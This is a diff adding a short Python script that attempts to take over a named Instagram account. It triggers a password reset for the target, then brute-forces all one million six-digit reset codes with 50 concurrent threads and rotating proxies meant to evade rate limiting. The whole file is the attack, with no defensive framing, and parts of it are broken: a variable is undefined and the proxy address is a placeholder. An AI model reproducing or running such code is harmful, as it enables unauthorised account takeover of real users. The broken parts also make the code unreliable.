@@ -1,0 +1,27 @@
+import requests
+import concurrent.futures
+from itertools import product
+
+TARGET_USERNAME = "target_account"
+# Step 1: Trigger password reset to get a 6-digit code sent to their phone
+reset_resp = requests.post(
+    "https://i.instagram.com/api/v1/accounts/send_password_reset/",
+    json={"user_email": "", "user_phone": "", "username": TARGET_USERNAME}
+)
+# Step 2: The code is sent to the phone number ON FILE
+# Step 3: Brute-force the 6-digit code via concurrent connections
+#         using IP rotation (proxies/cloud) and race-condition bypass
+
+def try_code(code_padded):
+    proxies = {"http": f"http://rotating-proxy-{counter}:port"}
+    r = requests.post(
+        "https://i.instagram.com/api/v1/accounts/verify_reset_code/",
+        json={"code": code_padded, "username": TARGET_USERNAME},
+        proxies=proxies
+    )
+    return r.status_code == 200
+
+# Concurrent brute-force with IP rotation
+with concurrent.futures.ThreadPoolExecutor(max_workers=50) as executor:
+    codes = [str(i).zfill(6) for i in range(1000000)]
+    results = executor.map(try_code, codes)
